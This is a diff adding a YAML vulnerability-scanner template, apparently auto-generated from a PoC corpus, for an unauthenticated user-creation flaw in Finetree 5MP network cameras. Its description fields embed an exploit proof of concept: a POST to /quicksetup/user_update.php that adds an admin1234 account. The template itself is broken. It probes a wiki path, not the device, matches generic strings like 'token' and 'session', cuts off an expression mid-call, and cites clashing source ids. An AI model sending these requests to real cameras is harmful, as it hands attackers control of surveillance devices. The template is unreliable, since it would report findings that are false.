@@ -1,0 +1,125 @@
+Id:
+VulnIde: 'vuln-Tss-13427'
+Name: 'CNVD-2021-42372_Finetree 5MP 摄像机 user_pop.php 任意用户添加漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/wiki/iot/Finetree/Finetree%205MP%20%E6%91%84%E5%83%8F%E6%9C%BA%20user_pop.php%20%E4%BB%BB%E6%84%8F%E7%94%A8%E6%88%B7%E6%B7%BB%E5%8A%A0%E6%BC%8F%E6%B4%9E%20CNVD-2021-42372.html'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      login success
+      登录成功
+      admin admin
+      HTTP/1.1 200
+      token
+      session
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CNVD-2021-42372_Finetree 5MP 摄像机 user_pop.php 任意用户添加漏洞
+  
+  【复现要点（语料节选）】
+  %3Cbr%3ECNVD-2021-42372_Finetree 5MP 摄像机 user_pop.php 任意用户添加漏洞%3Cbr%3E%3Cbr%3E
+   %3Cdiv class="row-fluid"%3E
+   %3Cdiv class="span4"%3E
+   %3Ca class="btn btn-primary" href="/user/add"%3E增加用户%3C/a%3E
+   %3C/div%3E
+   %3C/div%3E
+  %3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3Eid: CNVD-2021-42372
+  info:
+   name: Finetree 5MP 摄像机 user_pop.php 任意用户添加漏洞
+   author: zan8in
+   severity: high
+   description: |
+   Finetree 5MP 摄像机 user_pop.php文件存在未授权任意用户添加，攻击者添加后可以获取后台权限
+   p="Finetree-5MP-Network-Camera"
+   reference:
+   - http://wiki.peiqi.tech/wiki/iot/Finetree/Finetree%205MP%20%E6%91%84%E5%83%8F%E6%9C%BA%20user_pop.php%20%E4%BB%BB%E6%84%8F%E7%94%A8%E6%88%B7%E6%B7%BB%E5%8A%A0%E6%BC%8F%E6%B4%9E%20CNVD-2021-42372.html
+  rules:
+   r0:
+   request:
+   method: GET
+   path: /quicksetup/user_pop.php?method=add
+   expression: response.status == 200 && response.body.bcontains(b'name="user_name_field"') && response.body.bcontains(b'name="password_field"') && response.body.bcontains(b'name="confirm_password_field"')
+   r1:
+   request:
+   method: POST
+   path: /quicksetup/user_update.php
+   body: "method=add&user=admin1234&pwd=admin1234&group=2&ptz_enable=0"
+   expression: response.status == 200 && response.headers["server"].contains(
+  
+  【判定依据】响应出现登录/授权成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-26137）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=126137
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CNVD-2021-42372_Finetree 5MP 摄像机 user_pop.php 任意用户添加漏洞
+    Description: |
+      【语料描述】CNVD-2021-42372_Finetree 5MP 摄像机 user_pop.php 任意用户添加漏洞
+      
+      【复现要点（语料节选）】
+      %3Cbr%3ECNVD-2021-42372_Finetree 5MP 摄像机 user_pop.php 任意用户添加漏洞%3Cbr%3E%3Cbr%3E
+       %3Cdiv class="row-fluid"%3E
+       %3Cdiv class="span4"%3E
+       %3Ca class="btn btn-primary" href="/user/add"%3E增加用户%3C/a%3E
+       %3C/div%3E
+       %3C/div%3E
+      %3Cbr%3E%3Cbr%3E%3Cpre class="brush:bash;toolbar:false"%3Eid: CNVD-2021-42372
+      info:
+       name: Finetree 5MP 摄像机 user_pop.php 任意用户添加漏洞
+       author: zan8in
+       severity: high
+       description: |
+       Finetree 5MP 摄像机 user_pop.php文件存在未授权任意用户添加，攻击者添加后可以获取后台权限
+       p="Finetree-5MP-Network-Camera"
+       reference:
+       - http://wiki.peiqi.tech/wiki/iot/Finetree/Finetree%205MP%20%E6%91%84%E5%83%8F%E6%9C%BA%20user_pop.php%20%E4%BB%BB%E6%84%8F%E7%94%A8%E6%88%B7%E6%B7%BB%E5%8A%A0%E6%BC%8F%E6%B4%9E%20CNVD-2021-42372.html
+      rules:
+       r0:
+       request:
+       method: GET
+       path: /quicksetup/user_pop.php?method=add
+       expression: response.status == 200 && response.body.bcontains(b'name="user_name_field"') && response.body.bcontains(b'name="password_field"') && response.body.bcontains(b'name="confirm_password_field"')
+       r1:
+       request:
+       method: POST
+       path: /quicksetup/user_update.php
+       body: "method=add&user=admin1234&pwd=admin1234&group=2&ptz_enable=0"
+       expression: response.status == 200 && response.headers["server"].contains(
+      
+      【判定依据】响应出现登录/授权成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-26137）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-26137)
+    Description: |
+      [Corpus] Authentication Bypass / Unauthorized Access in the component described by the article (aid-26137). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
